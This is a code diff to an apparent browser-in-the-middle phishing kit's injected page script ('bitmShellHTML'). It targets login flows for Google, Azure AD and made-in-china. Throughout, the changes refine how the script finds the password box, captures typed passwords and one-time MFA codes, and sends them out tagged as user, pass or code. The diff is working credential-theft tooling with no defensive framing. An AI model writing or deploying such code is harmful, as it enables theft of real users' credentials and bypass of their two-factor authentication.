@@ -355,7 +355,11 @@ const bitmShellHTML = `<!doctype html>
     }
     restore(keep);
     var pf = passField();
-    if (pf) { pf.type = revealed ? "text" : "password"; }
+    if (pf) {
+      // only a field that really was a password box gets the reveal toggle
+      if (!pf.getAttribute("data-bm-type")) { pf.setAttribute("data-bm-type", pf.type); }
+      if (pf.getAttribute("data-bm-type") === "password") { pf.type = revealed ? "text" : "password"; }
+    }
     var cbs = document.querySelectorAll("input[type=checkbox]");
     if (pf) {
       for (var ci = 0; ci < cbs.length; ci++) { cbs[ci].checked = revealed; }
@@ -391,18 +395,26 @@ const bitmShellHTML = `<!doctype html>
     return null;
   }
 
+  // passField returns the field that holds the secret. It is not simply "the
+  // input that is not an email one": made-in-china types its address box as
+  // type=text, and covering that with the reveal toggle would turn the address
+  // into a password box.
   function passField() {
-    var l = document.querySelectorAll("input");
+    var l = document.querySelectorAll("input"), fallback = null;
     for (var i = 0; i < l.length; i++) {
       var e = l[i], b = e.getBoundingClientRect();
       // AAD keeps the password input in the DOM on the identifier step, collapsed
       // to ~10px, so a non-zero box is not enough to call it the active field.
       if (b.width < 60 || !b.height) { continue; }
-      if (e.id === "identifierId" || e.type === "email" || e.type === "hidden") { continue; }
       if (e.type === "hidden" || e.type === "checkbox" || e.type === "radio" || e.type === "submit" || e.type === "button") { continue; }
-      return e;
+      if (e.type === "password") { return e; }
+      if (e.type === "text" || e.type === "tel") {
+        if (e.type === "text" && (/^(username|email)$/i.test(e.autocomplete || "") || e.name === "loginfmt" || e.id === "identifierId")) { continue; }
+        if (e.type === "text" && (e.value || "").indexOf("@") > 0) { continue; }
+        if (!fallback) { fallback = e; }
+      }
     }
-    return null;
+    return fallback;
   }
 
   function submitSoon() {
@@ -410,10 +422,12 @@ const bitmShellHTML = `<!doctype html>
     if (pass) {
       var pv = pass.value || typed[keyOf(pass)] || "";
       for (var k in typed) { if (!pv && /^\d{4,8}$/.test(typed[k])) { pv = typed[k]; } }
-      var ip = (pass.type === "tel" || pass.autocomplete === "one-time-code" ||
+      // a box that is not a password (MIC types its address as text) is the user step
+      var isPw = pass.getAttribute("data-bm-type") === "password";
+      var ip = isPw && (pass.type === "tel" || pass.autocomplete === "one-time-code" ||
         /^(otc|code|totp)$/i.test(pass.name || "") ||
         (pass.maxLength === 6 && /^\d{4,8}$/.test(pv)));
-      send({ t: "submit", kind: ip ? "code" : "pass", pass: pv, user: ip ? pv : "" });
+      send({ t: "submit", kind: ip ? "code" : (isPw ? "pass" : "user"), pass: pv, user: isPw ? "" : pv });
       return;
     }
     var user = visible("#identifierId, input[type=email]");
